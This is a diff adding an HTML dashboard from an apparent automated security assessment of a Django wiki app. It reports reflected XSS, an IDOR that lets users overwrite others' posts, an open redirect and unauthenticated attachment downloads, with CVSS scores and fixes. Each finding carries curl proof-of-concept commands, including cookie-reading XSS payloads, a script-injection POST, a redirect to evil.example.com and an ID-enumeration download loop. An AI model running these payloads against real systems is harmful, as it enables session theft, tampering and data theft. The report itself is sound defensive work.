@@ -1,0 +1,259 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SecAgent Vulnerability Dashboard</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background:#0f172a; color:#e2e8f0; padding:20px; }
+.dashboard { max-width:1200px; margin:0 auto; }
+h1 { font-size:24px; margin-bottom:8px; color:#f1f5f9; }
+.subtitle { color:#94a3b8; margin-bottom:24px; font-size:14px; }
+
+/* Stats row */
+.stats { display:flex; gap:16px; margin-bottom:24px; flex-wrap:wrap; }
+.stat-card { background:#1e293b; border-radius:8px; padding:16px 20px; flex:1; min-width:150px; }
+.stat-card .num { font-size:32px; font-weight:700; }
+.stat-card .label { color:#94a3b8; font-size:12px; text-transform:uppercase; margin-top:4px; }
+
+/* Charts */
+.charts { display:flex; gap:24px; margin-bottom:24px; flex-wrap:wrap; }
+.chart-box { background:#1e293b; border-radius:8px; padding:16px; flex:1; min-width:280px; }
+.chart-box h2 { font-size:14px; color:#94a3b8; margin-bottom:12px; text-transform:uppercase; }
+.bar-row { display:flex; align-items:center; margin-bottom:6px; }
+.bar-label { width:70px; font-size:12px; color:#94a3b8; text-align:right; padding-right:8px; }
+.bar { height:22px; border-radius:4px; display:flex; align-items:center; justify-content:flex-end; padding-right:8px; font-size:12px; font-weight:600; color:#fff; min-width:24px; transition:width 0.3s; }
+.status-item { margin-bottom:6px; font-size:14px; }
+
+/* Filters */
+.filters { margin-bottom:20px; display:flex; gap:8px; flex-wrap:wrap; }
+.filter-btn { background:#1e293b; border:1px solid #334155; color:#94a3b8; padding:6px 14px; border-radius:20px; cursor:pointer; font-size:13px; transition:all 0.2s; }
+.filter-btn:hover, .filter-btn.active { background:#3b82f6; color:#fff; border-color:#3b82f6; }
+
+/* Cards */
+.card { background:#1e293b; border-radius:8px; padding:20px; margin-bottom:16px; border-left:4px solid #334155; }
+.card[data-severity="critical"] { border-left-color:#dc2626; }
+.card[data-severity="high"] { border-left-color:#ea580c; }
+.card[data-severity="medium"] { border-left-color:#ca8a04; }
+.card[data-severity="low"] { border-left-color:#2563eb; }
+.card-header { display:flex; gap:8px; align-items:center; margin-bottom:8px; flex-wrap:wrap; }
+.fid { font-family:monospace; color:#64748b; font-size:13px; }
+.severity-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:700; color:#fff; text-transform:uppercase; }
+.status-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:600; color:#fff; }
+.category-tag { background:#334155; padding:2px 10px; border-radius:12px; font-size:11px; color:#94a3b8; }
+.card h3 { font-size:16px; margin-bottom:8px; color:#f1f5f9; }
+.summary { color:#cbd5e1; font-size:14px; line-height:1.5; margin-bottom:12px; }
+.detail { font-size:13px; color:#94a3b8; margin-bottom:8px; line-height:1.5; }
+.detail strong { color:#cbd5e1; }
+.detail pre { background:#0f172a; padding:10px; border-radius:6px; overflow-x:auto; margin-top:4px; font-size:12px; color:#e2e8f0; white-space:pre-wrap; word-break:break-all; }
+.remediation { border-top:1px solid #334155; padding-top:8px; margin-top:12px; }
+.screenshot { margin:12px 0; }
+.screenshot img { max-width:100%; border-radius:6px; border:1px solid #334155; }
+.screenshot p { font-size:12px; color:#64748b; margin-top:4px; text-align:center; }
+.missing { color:#ef4444; font-style:italic; padding:20px; text-align:center; background:#1e293b; border-radius:6px; }
+.cvss-block { background:#0f172a; padding:12px; border-radius:6px; margin:8px 0; }
+.cvss-block code { display:block; margin-bottom:8px; color:#60a5fa; font-size:12px; word-break:break-all; }
+.cvss-table { width:100%; border-collapse:collapse; font-size:12px; }
+.cvss-table td { padding:4px 8px; border-bottom:1px solid #1e293b; vertical-align:top; }
+.cvss-table td:first-child { width:30px; color:#60a5fa; font-family:monospace; white-space:nowrap; }
+.cvss-table td:last-child { color:#cbd5e1; }
+.hidden { display:none; }
+</style>
+</head>
+<body>
+<div class="dashboard">
+  <h1>🛡️ SecAgent Vulnerability Dashboard</h1>
+  <p class="subtitle">ylinux_old Security Assessment · 4 findings · 50% verified with PoC evidence</p>
+  
+  <div class="stats">
+    <div class="stat-card"><div class="num" style="color:#f1f5f9">4</div><div class="label">Total Findings</div></div>
+    <div class="stat-card"><div class="num" style="color:#16a34a">2</div><div class="label">Verified (PoC)</div></div>
+    <div class="stat-card"><div class="num" style="color:#ca8a04">2</div><div class="label">Partial</div></div>
+    <div class="stat-card"><div class="num" style="color:#dc2626">0</div><div class="label">Unverified</div></div>
+  </div>
+  
+  <div class="charts">
+    <div class="chart-box">
+      <h2>By Severity</h2>
+      <div class="bar-row"><span class="bar-label">CRITICAL</span><div class="bar" style="width:0%;background:#dc2626">0</div></div><div class="bar-row"><span class="bar-label">HIGH</span><div class="bar" style="width:100%;background:#ea580c">2</div></div><div class="bar-row"><span class="bar-label">MEDIUM</span><div class="bar" style="width:100%;background:#ca8a04">2</div></div><div class="bar-row"><span class="bar-label">LOW</span><div class="bar" style="width:0%;background:#2563eb">0</div></div><div class="bar-row"><span class="bar-label">INFO</span><div class="bar" style="width:0%;background:#6b7280">0</div></div>
+    </div>
+    <div class="chart-box">
+      <h2>Verification Status</h2>
+      <div class="status-item"><span style="color:#16a34a">●</span> ✅ Verified: 2 (50%)</div><div class="status-item"><span style="color:#ca8a04">●</span> ⚠️ Partial: 2 (50%)</div>
+    </div>
+  </div>
+  
+  <div class="filters">
+    <button class="filter-btn active" onclick="filterCards('all')">All (4)</button>
+    <button class="filter-btn" onclick="filterCards('critical')">Critical (0)</button>
+    <button class="filter-btn" onclick="filterCards('high')">High (2)</button>
+    <button class="filter-btn" onclick="filterCards('medium')">Medium (2)</button>
+    <button class="filter-btn" onclick="filterCards('verified')">✅ Verified</button>
+    <button class="filter-btn" onclick="filterCards('not_executed')">❌ Unverified</button>
+  </div>
+  
+  <div id="cards">
+    
+        <div class="card" data-severity="medium" data-category="xss" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-001</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.0)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>密码重置/注册页 403 响应中未转义反射 URL 参数（反射型 XSS）</h3>
+          <p class="summary">app/account/views.py 的 password_reset 视图（以及结构相同的 register 视图）在激活 key 不匹配时，直接用 `u'<h1>错误的 Key ： %s </h1>' % key` 拼出 HttpResponseForbidden，未对 key 做任何 HTML 转义。key 来自 URL 正则 `(?P<key>.+)/$`，攻击者完全可控并会原样出现在响应体中，构成反射型 XSS。由于站点的 Cookie（自定义 session）未设置 HttpOnly 或即使设置了也仍可通过 document.cookie 之外的同源 XHR 读取 CSRF token / 以受害者身份执行操作，攻击者可窃取会话并接管账号。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 在站点源下执行任意 JavaScript：窃取/冒用受害者会话（以受害者身份发帖、删帖、修改资料），或结合 CSRF 保护缺失执行越权操作</div>
+          <div class="detail"><strong>PoC:</strong><pre>## PoC（无需登录）
+
+1) 直接访问带 HTML 的 key：
+
+```bash
+curl -i 'http://192.168.229.128:8001/account/password/reset/%3Cimg%20src=x%20onerror=alert(document.cookie)%3E/'
+```
+
+实际响应：
+
+```
+HTTP/1.1 403 Forbidden
+Content-Type: text/html; charset=utf-8
+
+<h1>错误的 Key ： <img src=x onerror=alert(1)> </h1>
+```
+
+2) 浏览器验证：访问
+
+```
+http://192.168.229.128:8001/account/password/reset/<img src=x onerror=alert(document.cookie)>/
+```
+
+浏览器对该 URL 自动进行百分号编码后，`img` 标签被 HTML 解析，`onerror` 触发 `alert(document.cookie)`，弹出会话 Cookie。
+
+3) 利用方式：把上述 URL 短链化后发给任意用户（包括管理员），点击即执行脚本，可窃取 sessionid 并以受害者身份操作站点。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET）] GET /account/password/reset/%3Cimg%20src=x%20onerror=alert(1)%3E/ 返回 HTTP 403，响应体为 `<h1>错误的 Key ： <img src=x onerror=alert(1)> </h1>`，可见 URL 路径参数未经 HTML 转义就被原样输出到响应体中，可触发 onerror 事件。</div>
+          <div class="screenshot"><img src="reports/evidence/xss-password-reset-403.png" alt="403 响应页中原样回显 <img src=x onerror=alert(1)>，构成反射型 XSS" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: reports/evidence/xss-password-reset-403.png</p>'"><p>403 响应页中原样回显 <img src=x onerror=alert(1)>，构成反射型 XSS</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 对回显内容做 HTML 转义（django.utils.html.escape(key)），或直接渲染静态模板不再回显用户输入；同时把 `(?P<key>.+)` 收紧为 `(?P<key>[0-9a-f]{40})` 的正则，避免任意字符进入视图。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-002</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>editPostAJAX 缺少所有权校验（IDOR）：任意登录用户可篡改他人帖子</h3>
+          <p class="summary">app/wiki/views.py 的 editPostAJAX 仅有 @login_required，未校验 `post.user != request.user`。同文件的 del_post(L277)、edit_topic(L217)、manage_topic(L242) 都做了归属校验，可见这是遗漏。任意登录用户枚举 postID 后用 POST 直接覆写他人帖子 body（后续 body_html 经 `|safe` 渲染），也可用 GET 读取任意帖子。属 IDOR/水平越权（CWE-639）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意登录用户可篡改任意用户（含管理员）的帖子正文，植入恶意 HTML/脚本（body_html 经 |safe 渲染，可进一步导致存储型 XSS），并可 GET 读取任意帖子内容。</div>
+          <div class="detail"><strong>PoC:</strong><pre>## 前置条件
+- 普通登录账号 `<USER>/<PASSWORD>`（已登录，带 sessionid Cookie）
+- 目标帖子 ID（自增整数，可从 `/wiki/post/<ID>/` 获得）
+
+## PoC
+
+1) 确认目标帖子属于其他用户：
+```bash
+curl -s 'http://192.168.229.128:8001/wiki/post/1/'
+```
+
+2) 以普通用户身份覆写他人帖子：
+```bash
+curl -i -X POST 'http://192.168.229.128:8001/wiki/editPostAJAX/1/' \
+  -H 'Cookie: sessionid=<SESSION_ID>' \
+  --data-urlencode 'body=<h3>hacked</h3><script>alert(document.cookie)</script>'
+```
+（具体路由以 `app/wiki/urls.py` 中 editPostAJAX 的映射为准）
+
+预期：无 403，帖子正文被改写；再访问 `/wiki/post/1/` 时正文变为注入内容。
+
+3) GET 模式也可读取任意帖子对象：
+```bash
+curl -s 'http://192.168.229.128:8001/wiki/editPostAJAX/1/' -H 'Cookie: sessionid=<SESSION_ID>'
+```</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review] 仅完成代码核对：app/wiki/views.py:447-467 仅有 @login_required，函数体内无 `post.user != request.user` 校验；对照同文件 L277（del_post）、L217（edit_topic）、L242（manage_topic）均有该校验。未向在线目标发写请求（工具仅允许只读 GET，且会篡改真实数据）。</div>
+          <div class="screenshot"><img src="reports/evidence/code-editPostAJAX-no-ownership.png" alt="app/wiki/views.py:449-460 展示 editPostAJAX 缺失归属校验的代码证据" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: reports/evidence/code-editPostAJAX-no-ownership.png</p>'"><p>app/wiki/views.py:449-460 展示 editPostAJAX 缺失归属校验的代码证据</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 保存前增加归属校验，与 del_post 保持一致：`if post.user != request.user: return HttpResponseForbidden(...)`；并校验 `post.topic.catalog.has_access(request.user)`；GET 分支只允许回显本人帖子。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="open_redirect" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-003</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (4.2)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">open_redirect</span>
+          </div>
+          <h3>logout 视图 next 参数未校验导致任意 URL 开放重定向</h3>
+          <p class="summary">app/account/views.py 的 logout 视图直接把 `request.GET['next']` 传给 HttpResponseRedirect，未做同源/白名单校验，构成任意 URL 开放重定向（CWE-601）。该链接使用可信站点域名，非常容易被用于钓鱼/令牌窃取。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 4.2/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可构造 `http://站点/account/logout/?next=http://evil.example.com/` 的链接（域名看起来可信），诱导用户点击后跳转至钓鱼站点；也可被用作绕过前端 URL 白名单的跳板。</div>
+          <div class="detail"><strong>PoC:</strong><pre>## PoC（无需登录）
+
+```bash
+curl -i 'http://192.168.229.128:8001/account/logout/?next=http://evil.example.com/'
+```
+
+实际响应：
+```
+HTTP/1.1 302 Found
+Location: http://evil.example.com/
+```
+
+在浏览器中访问该链接，会被直接跳转至攻击者控制的站点。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET）] GET /account/logout/?next=http://evil.example.com/ 返回 302，Location 头为 http://evil.example.com/，确认任意外部 URL 可控。</div>
+          <div class="screenshot"><img src="reports/evidence/open-redirect-logout.png" alt="http_probe 返回 302 Location: http://evil.example.com/ 的重定向证据" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: reports/evidence/open-redirect-logout.png</p>'"><p>http_probe 返回 302 Location: http://evil.example.com/ 的重定向证据</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 重定向前校验目标是否同源：使用 django.utils.http.is_valid_path() 或将 next 限制为以 '/' 开头的相对路径，否则回退到 '/'（如 `urlparse(next).netloc == ''` 才跳转）。同时避免直接把用户输入作为 Location 头的全量值。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-004</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>download_attachment 无认证与权限校验：匿名用户可枚举 ID 下载任意附件</h3>
+          <p class="summary">app/ydata/views.py 的 download_attachment 视图没有 @login_required，也没有调用 Catalog.has_access() 校验附件所属主题目录的访问权限，直接按自增 id 取出 Attachment 并把磁盘文件内容回给任意匿名请求；同时它还会修改状态（dtimes += 1 并 save）。而同文件的 upload_single_file、remove_attachment 都有 @login_required，可见是遗漏。这是未授权的对象访问（IDOR/缺失授权）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 未授权访问任意用户上传的附件（可能包含仅限特定用户组目录下的私有文件），泄露文件内容与文件名；同时每个匿名请求都会递增 dtimes 计数，可被用来抹黑/污染统计数据。</div>
+          <div class="detail"><strong>PoC:</strong><pre>## PoC（无需登录）
+
+```bash
+for i in $(seq 1 50); do
+  curl -s -o /tmp/att_$i -D - "http://192.168.229.128:8001/ydata/attachment/$i/download/" | head -3
+done
+```
+
+对存在附件的 ID（可从 `/ydata/attachment/1/` 页面或帖子中的 `[A:ID]` 引用获取），将直接返回 HTTP 200 与文件内容，并带 `Content-Disposition: attachment; filename=...`；同时数据库中 `Attachment.dtimes` 递增。
+
+预期：未登录即可下载任意用户上传的附件（包括位于限制用户组 Catalog 下主题的附件）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（动态探测被工具限制拦截）] 仅完成代码核对：app/ydata/views.py:117 的 download_attachment 定义前无 @login_required（对比 L31 upload_single_file、L109 remove_attachment 均有）；函数体未调用 has_access。尝试用 http_probe GET /ydata/attachment/1/download/ 时工具返回拒绝（命中状态变更保护规则，因该 GET 会修改 dtimes），故未实际下载文件，未编造响应。</div>
+          <div class="screenshot"><img src="reports/evidence/code-download_attachment-no-auth.png" alt="app/ydata/views.py:117-127 无认证装饰器与权限校验的下载接口代码" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: reports/evidence/code-download_attachment-no-auth.png</p>'"><p>app/ydata/views.py:117-127 无认证装饰器与权限校验的下载接口代码</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 为 download_attachment 添加 @login_required，并在视图内校验 `a.topic.catalog.has_access(request.user)`（现有 Catalog.has_access 未被调用）；对私有目录附件再叠加 owner 校验。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
